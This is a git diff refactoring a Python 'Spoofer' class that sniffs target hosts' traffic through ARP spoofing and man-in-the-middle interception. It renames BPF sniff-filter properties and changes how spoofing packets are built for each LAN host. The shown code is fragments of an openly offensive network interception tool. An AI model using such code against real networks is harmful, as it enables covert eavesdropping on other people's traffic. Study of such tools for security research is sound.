@@ -13,8 +13,12 @@ from network_entity.LANMapper import LANMapper
 
 
 class Spoofer(ActiveNetworkEntity, ABC):
+    """Sniff targets' traffic using MITM and arp-spoofing."""
 
-    def __init__(self, interface: NetworkInterface = None, route: Route = None, output_file: str = None, study_time=90,
+    def __init__(self, interface: NetworkInterface = None,
+                 route: Route = None,
+                 output_file: str = None,
+                 study_time=90,
                  should_scan=False):
         """
         :param study_time: Time to listen and study the LAN before starting to sniff.
@@ -39,12 +43,12 @@ class Spoofer(ActiveNetworkEntity, ABC):
         logger.info(f"Target {target_ip} added.")
 
     @property
-    def targets_bpf(self) -> BPFFilter:
+    def __targets_filter(self) -> BPFFilter:
         return " or ".join((f"host {ip}" for ip in self._targets))
 
     @property
-    def sniff_filter(self) -> BPFFilter:
-        return f"({self.targets_bpf}) and ({ARP_REQUEST_BPF} or not (broadcast or multicast)) and not host {self.ip} and " \
+    def _sniff_filter(self) -> BPFFilter:
+        return f"({self.__targets_filter}) and ({ARP_REQUEST_BPF} or not (broadcast or multicast)) and not host {self.ip} and " \
                f"not ether src {self.mac} "
 
     def _handle_sniffed_packet(self, packet: Packet):
@@ -59,7 +63,7 @@ class Spoofer(ActiveNetworkEntity, ABC):
         """Spoof all connections of every spoofing target."""
         packets = []
         for target in self._targets:
-            for lan_entity in self.__mapper.lan_entities:
+            for lan_entity in self.__mapper.address_map:
                 if target != lan_entity and self.ip != lan_entity:
                     packets.append(self.__build_spoofing_packet(spoofed_ip=target,
                                                                 target_ip=lan_entity,
@@ -94,7 +98,7 @@ class Spoofer(ActiveNetworkEntity, ABC):
     def __dynamic_cleanup(self):
         logger.info("Dynamic cleanup for 30 seconds")
         scapy.sniff(
-            filter=f"({self.targets_bpf}) and {ARP_REQUEST_BPF} and not host {self.ip} and not ether src {self.mac}",
+            filter=f"({self.__targets_filter}) and {ARP_REQUEST_BPF} and not host {self.ip} and not ether src {self.mac}",
             iface=self.interface,
             timeout=15,
             prn=lambda p: self.__handle_arp_requests(p, is_cleanup=True))
